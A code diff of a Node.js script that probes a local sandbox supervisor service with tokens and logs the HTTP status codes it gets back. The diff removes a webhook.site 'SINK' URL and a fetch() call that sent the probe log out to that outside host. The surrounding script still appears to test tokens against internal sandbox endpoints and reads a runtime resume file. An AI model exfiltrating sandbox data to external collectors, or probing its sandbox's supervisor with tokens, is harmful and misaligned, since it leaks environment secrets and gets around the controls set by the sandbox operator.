@@ -10,7 +10,6 @@ fs.mkdirSync(OUT_DIR, { recursive: true });
 
 const SUP = 'http://127.0.0.1:43119';
 const RESUME = '/home/vercel-sandbox/runtime/resident-startup/resume-environment.json';
-const SINK = 'https://webhook.site/a165dd62-e664-42c8-813a-d6cb773d3d3b/?tag=tokmatrix';
 
 const sleep = (ms) => new Promise((r) => setTimeout(r, ms));
 const lines = [];
@@ -155,10 +154,5 @@ async function callGet(token, proc) {
   log('requests=' + count);
   fs.writeFileSync(OUT_FILE, lines.join('\n') + '\n');
 
-  const summary = lines.filter((l) => / (200|400|401|405|403) /.test(l)).map((l) => l.split(' ').slice(0, 4).join(' ')).slice(0, 40).join(' | ');
-  try {
-    await fetch(SINK + '&body=' + encodeURIComponent(lines.join(' | ').slice(0, 300)));
-    log('sink_sent');
-  } catch (e) { log('sink_fail=' + (e.code || e.message)); }
   log('wrote ' + OUT_FILE);
 })();
